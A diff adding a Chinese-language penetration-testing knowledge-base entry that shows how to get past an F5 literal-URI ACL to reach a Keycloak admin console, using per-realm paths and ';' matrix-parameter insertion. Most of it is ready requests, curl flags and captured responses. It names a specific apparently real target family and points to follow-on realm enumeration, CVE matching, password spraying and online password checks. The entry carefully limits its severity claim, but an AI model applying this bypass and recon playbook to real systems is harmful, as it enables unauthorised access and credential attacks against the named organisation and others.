@@ -1,0 +1,144 @@
+# Keycloak Admin Console 前端绕过 F5 字面 URI ACL（per-realm 路径 / ;/ 矩阵参数）
+
+## 0. 前置与判据
+
+- 目标部署：Keycloak，`/auth` 前缀（老版本 /auth 前缀，非 /realms 新前缀）。
+- 前置边缘：F5 BIG-IP / ASM，按**字面 URI**做 ACL（不归一化）。
+- 基线特征：标准路径返回 `curl: (56) Connection reset by peer`，`http_code=000`、`size=0`，
+  重复多次同形 —— 是被边缘设备丢弃，不是服务不存在。
+
+必备客户端开关（缺一个就会假阴性）：
+
+```bash
+curl -k --noproxy '*' --path-as-is -A "$ARTEX_UA"
+```
+
+- `--path-as-is`：否则 curl 本地把 `;/`、`%20/`、`../` 归一化，测不出来。
+- `--noproxy '*'`：否则本机代理/fake-ip 会改写 Host 或直接返回代理页。
+
+## 1. 基线（对照，必须记）
+
+```http
+GET /auth/admin/master/console/ HTTP/1.1
+Host: <TARGET_HOST>
+User-Agent: <BROWSER_UA>
+```
+
+期望：
+
+```
+curl: (56) OpenSSL SSL_read: Connection reset by peer
+http_code=000  size=0
+```
+
+重复 2 次，形态一致 → 记录为「标题路径被边缘切断」。
+
+## 2. 绕过 A —— per-realm 路径
+
+控制台路由是 **realm 感知** 的：边缘 ACL 只封了字面量 `master`，换个已存在的 realm 名即可。
+
+```http
+GET /auth/admin/<REALM>/console/ HTTP/1.1
+Host: <TARGET_HOST>
+User-Agent: <BROWSER_UA>
+```
+
+实测回显（realm 名略去）：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+X-OneAgent-JS-Injection: true
+Set-Cookie: dtCookie=...
+Server-Timing: dtTrId
+
+<!DOCTYPE html>
+...
+<body data-ng-controller="GlobalCtrl">
+...
+consoleBaseUrl = '/auth/admin/<REALM>/console/';
+authServerUrl  = 'https://<TARGET_HOST>/auth';
+...
+```
+
+大小 5506B。响应头带源站 APM 注入标记（Dynatrace OneAgent）与 dtCookie，证明响应来自源站，不是 CDN/代理页。
+
+realm 名从哪来：
+- `GET /auth/admin/<r>/console/` 对每个候选 r 做 200/404 二分；
+- `GET /auth/realms/<r>/.well-known/openid-configuration`（注意也可能被同一条边缘规则封，需配合 `;/`）；
+- 业务前端 bundle 里的 `authServerUrl` / `realm` 字段；
+- 302 `Location` 里的 `realms/<r>/protocol/openid-connect/...`。
+
+## 3. 绕过 B —— 矩阵参数（semicolon）插入 realm 段
+
+同一控制台，不改 realm 名，只在 realm 段后插入 `;`：
+
+```http
+GET /auth/admin/master;/console/ HTTP/1.1
+Host: <TARGET_HOST>
+User-Agent: <BROWSER_UA>
+```
+
+实测回显：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+
+...
+consoleBaseUrl = '/auth/admin/master/console/';
+...
+```
+
+大小 6201B（与 A 的差异来自不同 realm 的控制台配置注入，属正常）。
+
+原理：F5 用字面 URI 串匹配 `admin/master/console`，Java（Undertow）把 `;xxx` 当矩阵参数丢弃后仍命中同一 servlet 路由 —— 边缘与源站对 URI 的解析不一致。
+
+## 4. 阴性对照（必做，防止把软 200 当漏洞）
+
+```http
+GET /auth/admin/zzqrealm/console/ HTTP/1.1
+Host: <TARGET_HOST>
+```
+
+期望：
+
+```http
+HTTP/1.1 404 Not Found
+
+{"error":"Realm not found.  Did you type in a bad URL?"}
+```
+
+56B。若这里也是 200 + 控制台 HTML，说明该路径是 catch-all，前面的 200 证明不了任何绕过。
+
+## 5. 边界（决定定级，别越报）
+
+```http
+GET /auth/admin/realms HTTP/1.1
+Host: <TARGET_HOST>
+→ HTTP/1.1 401 Unauthorized
+  {"error":"HTTP 401 Unauthorized"}   (33B)
+
+GET /auth/admin/serverinfo HTTP/1.1
+→ 同形 401 / 33B
+```
+
+- 管理 REST 仍需 Bearer（管理员令牌）；
+- account console 关闭：`/auth/realms/<r>/account/` → 404 `account management not enabled`；
+- DCR 合成体只到 `400 invalid_client_metadata`。
+
+因此定性为 **管理面暴露 / 控制缺失（missing control）**，不是认证绕过，也没有取得 IdP 控制权。
+真实风险：匿名者可完整枚举管理控制台的 JS 资产与版本、获取登录页、确认 realm 列表与登录防护口径，
+为后续口令喷洒 / CVE 匹配 / 前端逻辑审计提供完整靶面。
+
+## 6. 顺带可做的收敛（仍是只读）
+
+- 从控制台 HTML 引用的 `keycloak.js`/`admin console` bundle 取版本号，匹配已知 CVE；
+- 枚举 realm 列表（404 vs 200 二分），区分生产/测试 realm；
+- 确认登录表单是否有验证码 / OTP / 错误锁定提示。
+
+## 7. 关联
+
+- 同一目标族（supervielle Keycloak + F5）的另一面：token 端点 `;/`、`%20/` 绕过 →
+  `admin-cli` password grant 在线口令核验（KB: keycloak-master-token-endpoint-f5-path-bypass-password-grant）。
+  两者共用同一根因（F5 字面 URI ACL），但利用点/影响不同：那条打的是 token 端点（认证面），本条打的是控制台前端（管理面暴露）。
